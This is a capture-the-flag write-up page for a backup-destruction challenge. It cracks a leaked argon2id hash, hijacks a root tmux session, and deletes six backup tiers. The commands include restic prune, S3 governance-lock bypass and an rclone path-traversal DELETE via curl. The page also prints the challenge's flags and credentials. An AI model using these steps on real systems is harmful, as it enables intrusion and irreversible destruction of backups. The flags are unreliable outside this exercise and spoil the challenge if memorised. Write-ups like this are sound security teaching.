@@ -1,0 +1,293 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Flack Safety · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="Crack an argon2id hash, drive a root tmux session, then destroy six backup tiers including an S3 Object-Lock bucket and an rclone remote reached by path traversal." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>flack-safety</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Flack Safety <span class="page-sub">destroy every backup tier</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-pwn">pwn</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{g0v3rn4nc3_41nt_s4f3::Zh1GtuPgXwgA}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{g0v3rn4nc3_41nt_s4f3::Zh1GtuPgXwgA}</code></p>
+</blockquote>
+<p><img src="../images/writeups/flack-safety-camera.jpg" alt="Challenge artwork: a camera in a public space" width="900" height="987" loading="lazy"></p>
+<p><em>A difficulty-3 destruction box and one of the event&#39;s meanest: there is no file to read — the flags only appear once you have destroyed all six backup tiers, append-only replicas and an S3 Object-Lock bucket included.</em></p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The task is a <em>destruction</em> challenge, not a normal &quot;read a file&quot; pwn: a workstation holds the
+&quot;security footage&quot; and the FLAGS are <strong>the backup tiers themselves</strong>. The internal dashboard
+(<code>backups-checker:8080</code>) checks six backup tiers, and when <strong>all six</strong> are destroyed it prints the
+two flags. So the objective is to delete every copy of the footage — including an append-only
+offsite replica, an S3 bucket protected by <strong>Object Lock (GOVERNANCE)</strong> and versioning, and a
+&quot;decommissioned&quot; rclone remote whose credentials are &quot;long gone&quot;.</p>
+<p>The chain: crack the leaked <code>/etc/shadow</code> argon2id hash → SSH in as <code>employee</code> → read the
+world-writable <code>/entrypoint.sh</code>, which discloses a <strong>root tmux session</strong> the employee can drive
+(and a world-writable <code>/etc/crontab</code>) → root → recover the backup credentials (restic password,
+REST + S3 creds) → destroy tiers 1–5 with <code>restic forget --prune</code> and an S3 object-version purge
+with <code>--bypass-governance-retention</code> → destroy tier 6 with an <strong>rclone path-traversal auth
+bypass</strong> (<code>/workstation/../workstation-legacy/...</code> returns 200 where a direct request is 403).</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="step-0-the-leaked-shadow-entry"><a class="wu-anchor" href="#step-0-the-leaked-shadow-entry" aria-hidden="true">#</a>Step 0 — The leaked shadow entry</h3>
+<p><code>fullpwn.flacksafety.zip</code> ships <code>/etc/shadow</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">employee:$argon2id$v=19$m=65536,t=3,p=1$NDY5NGRkNzY0MGY3MjI2MTk5NzRjMGI0NmU5ZTI1M2E$eEtk1leqd2ihD8UXpy3T7nX1edPWc7QNsxTwQCYhVGc</code></pre>
+      
+    </figure><p><strong>hashcat gotcha:</strong> mode <strong>34000</strong> (&quot;Argon2&quot; generic) is <em>broken</em> for <code>$argon2id$</code> — it returns a
+<strong>false positive</strong> (and even fails hashcat&#39;s own example). Use <strong>mode 70000 (Argon2id, bridged)</strong>:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">hashcat -m 70000 shadow.txt rockyou.txt --self-test-disable</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># cracked in the first ~380 rockyou entries at ~56 H/s  -&gt;  iloveme</span></span></span></code></pre>
+      
+    </figure><p><code>--self-test-disable</code> is required because the OpenCL kernel self-test fails on this GPU. Then
+(password auth is enabled):</p>
+<figure class="wu-code" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">ssh employee@&lt;target&gt;     <span class="hljs-comment"># password: iloveme</span></span></span></code></pre>
+      
+    </figure><h3 id="step-1-foothold-privesc-from-entrypointsh"><a class="wu-anchor" href="#step-1-foothold-privesc-from-entrypointsh" aria-hidden="true">#</a>Step 1 — Foothold + privesc from <code>/entrypoint.sh</code></h3>
+<p><code>/entrypoint.sh</code> is <strong>0777</strong> and reveals the entire design:</p>
+<ul>
+<li>It seeds the restic repos via <code>resticprofile</code>; root supercronic re-runs, every minute:
+<code>su -l employee -c &#39;resticprofile local-user.backup&#39;</code> and <code>resticprofile root.backup</code>.</li>
+<li>It builds <code>/tmp/legacy.txt</code> (the retired legacy repo path) and <strong>opens a ROOT tmux session
+named <code>ops</code> on employee&#39;s own socket</strong> with <code>tmux server-access -a employee</code> — so employee can
+drive a root shell:</li>
+</ul>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">tmux -S /tmp/tmux-1000/default list-sessions          <span class="hljs-comment"># shows session: ops</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">tmux -S /tmp/tmux-1000/default send-keys -t ops <span class="hljs-string">&#x27;&lt;cmd&gt;&#x27;</span> Enter</span></span></code></pre>
+      
+    </figure><p><code>/etc/crontab</code> is also <strong>0666</strong> (world-writable, run as root) — a second, slower privesc. We used
+it only to <em>stop</em> the re-backup loop (emptied it, saving <code>/tmp/crontab.bak</code>) so our deletions
+stuck.</p>
+<p>Our runners for both are in this folder: <code>ssh_run.py</code> (<code>employee</code>/<code>iloveme</code>) and <code>rootrun.py</code>
+(run a command as root through the tmux <code>ops</code> session). <code>id</code> in the <code>ops</code> session → <code>uid=0(root)</code>.</p>
+<h3 id="step-2-the-backup-infra-from-backupstxt-etcresticprofileprofilesyaml"><a class="wu-anchor" href="#step-2-the-backup-infra-from-backupstxt-etcresticprofileprofilesyaml" aria-hidden="true">#</a>Step 2 — The backup infra (from <code>~/backups.txt</code> + <code>/etc/resticprofile/profiles.yaml</code>)</h3>
+<ul>
+<li><strong>Restic password (all repos):</strong> <code>flack-footage</code></li>
+<li><strong>Remote creds:</strong> REST <code>workstation:flack-rest</code>; S3 <code>flack</code> / <code>flack-s3-secret</code></li>
+<li>The dashboard&#39;s own Rust source is downloadable at <code>http://backups-checker:8080/main.rs</code>
+(saved here as <code>checker_main.rs</code>). It defines the <strong>six tiers</strong> and their exact pass condition:</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Tier</th>
+<th>Where</th>
+<th>How we destroyed it</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>User Local Backup</td>
+<td><code>/home/employee/backups</code> (restic)</td>
+<td>as employee: <code>restic forget &lt;all-ids&gt; --prune</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>Root Local Backup</td>
+<td><code>/backups</code> (restic)</td>
+<td>as root: same</td>
+</tr>
+<tr>
+<td>3</td>
+<td>Offsite Replica</td>
+<td><code>rest:http://backups-server:8001/footage</code> (rclone <code>--append-only</code>)</td>
+<td><strong>append-only ⇒ can&#39;t DELETE.</strong> Push ≥2 <em>new</em> snapshots in the <strong>same host+path group</strong> (<code>restic backup /home/employee/footage --host workstation</code> ×2); the server-side <code>restic forget --keep-last 2 --prune</code> then drops the footage snapshots — &quot;it deleted itself&quot;</td>
+</tr>
+<tr>
+<td>4</td>
+<td>S3 Governance</td>
+<td><code>s3:http://backups-server:7070/footage</code> (versitygw, versioned + Object Lock)</td>
+<td><code>aws s3api list-object-versions</code> → <code>delete-objects</code> of every Version <strong>and</strong> DeleteMarker with <code>--bypass-governance-retention</code> (the lock is <em>GOVERNANCE</em>, so the key may bypass it); loop until zero versions remain → repo gone → restic &quot;no repository&quot;</td>
+</tr>
+<tr>
+<td>5</td>
+<td>Rclone Remote 1</td>
+<td><code>rest:http://backups-server:8000/workstation/footage</code> (rclone <code>--private-repos</code>)</td>
+<td>as root: <code>restic forget &lt;ids&gt; --prune</code> using <code>workstation:flack-rest</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>Old Rclone Remote</td>
+<td><code>/data/rclone/workstation-legacy</code> on the server (intact while <em>any</em> file remains)</td>
+<td><strong>rclone path-traversal auth bypass</strong> (below)</td>
+</tr>
+</tbody></table>
+<p>Tier 4 (S3 Governance) → flag 1. Tier 6 (Old Rclone Remote) → flag 2.</p>
+<h3 id="step-3-tier-6-rclone-path-traversal-auth-bypass-flag-2"><a class="wu-anchor" href="#step-3-tier-6-rclone-path-traversal-auth-bypass-flag-2" aria-hidden="true">#</a>Step 3 — Tier 6: rclone path-traversal auth bypass → flag 2</h3>
+<p>The dashboard&#39;s <code>legacy()</code> check is the strictest: the tier is <em>intact while any file at all</em>
+remains under <code>/data/rclone/workstation-legacy</code>. A <strong>direct</strong> request to <code>/workstation-legacy/...</code>
+is <strong>403</strong> (the <code>--private-repos</code> ACL only allows <code>workstation</code>). But the path is not normalised, so
+traversing <em>through</em> the permitted repo reaches it and returns <strong>200</strong>:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">curl --path-as-is -u workstation:flack-rest -X DELETE \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  http://backups-server:8000/workstation/../workstation-legacy/footage/&lt;object&gt;</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-comment"># -&gt; 200   (direct .../workstation-legacy/... -&gt; 403)</span></span></span></code></pre>
+      
+    </figure><p>Walk the whole repo — <code>config</code>, <code>keys/*</code>, <code>snapshots/*</code>, <code>index/*</code>, <code>data/*/*</code> — until the
+directory holds no files. The dashboard flips tier 6 to <code>destroyed</code> and prints flag 2.</p>
+<h3 id="step-4-read-the-flags-off-the-dashboard"><a class="wu-anchor" href="#step-4-read-the-flags-off-the-dashboard" aria-hidden="true">#</a>Step 4 — read the flags off the dashboard</h3>
+<p>Once all six tiers read <code>destroyed</code>, the dashboard page prints both flags (also verifiable with
+<code>dash.py</code>, which curls the dashboard over the employee SSH session and greps <code>PP{...}</code>):</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">python3 ssh_run.py <span class="hljs-string">&quot;curl -s http://backups-checker:8080/&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">python3 dash.py</span></span></code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">PP{g0v3rn4nc3_41nt_s4f3::Zh1GtuPgXwgA}         # Tier 4 — S3 Governance
+PP{p4th_tr4v3rs4l5_3v3rywh3r3::-W6km0eyl8Ro}   # Tier 6 — Old Rclone Remote</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong>hashcat mode 34000 lies.</strong> It reports a false positive on <code>$argon2id$</code>. Use <strong>mode 70000</strong> and
+<code>--self-test-disable</code>.</li>
+<li><strong><code>restic forget</code> needs explicit snapshot IDs</strong> (or a real policy). <code>--keep-last 0</code> is rejected
+with &quot;no policy was specified&quot;, and <code>--no-lock</code> is <strong>invalid</strong> for <code>forget</code> (it <em>is</em> valid for
+<code>find</code>, which the dashboard uses).</li>
+<li><strong>Default <code>forget</code> grouping is host+path.</strong> New &quot;empty&quot; snapshots must match the victim
+snapshot&#39;s <strong>host <em>and</em> path</strong> or they land in a different <code>--keep-last-N</code> group and nothing is
+pruned from the append-only offsite replica.</li>
+<li><strong>The re-backup cron fights you.</strong> supercronic re-seeds every minute; stop it first by emptying
+the world-writable <code>/etc/crontab</code> (keep a backup).</li>
+<li><strong><code>aws</code> CLI hangs on IMDS</strong> in this cluster — set <code>AWS_EC2_METADATA_DISABLED=true</code> (and a region).</li>
+<li><strong>The S3 lock is GOVERNANCE, not COMPLIANCE</strong> — that is the whole point of tier 4; the key can
+bypass its own retention via <code>--bypass-governance-retention</code>.</li>
+<li>Tier 3&#39;s &quot;it deleted itself&quot; is not a bug in us: we pushed two <em>newer</em> snapshots and the
+server-side retention policy did the deletion.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#step-0-the-leaked-shadow-entry">Step 0 — The leaked shadow entry</a></li><li><a href="#step-1-foothold-privesc-from-entrypointsh">Step 1 — Foothold + privesc from /entrypoint.sh</a></li><li><a href="#step-2-the-backup-infra-from-backupstxt-etcresticprofileprofilesyaml">Step 2 — The backup infra (from ~/backups.txt + /etc/resticprofile/profiles.yaml)</a></li><li><a href="#step-3-tier-6-rclone-path-traversal-auth-bypass-flag-2">Step 3 — Tier 6: rclone path-traversal auth bypass → flag 2</a></li><li><a href="#step-4-read-the-flags-off-the-dashboard">Step 4 — read the flags off the dashboard</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="fishies.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Fishies</span></a>
+    <a class="wu-pager-link wu-pager-next" href="fs-enc.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">FS Enc</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
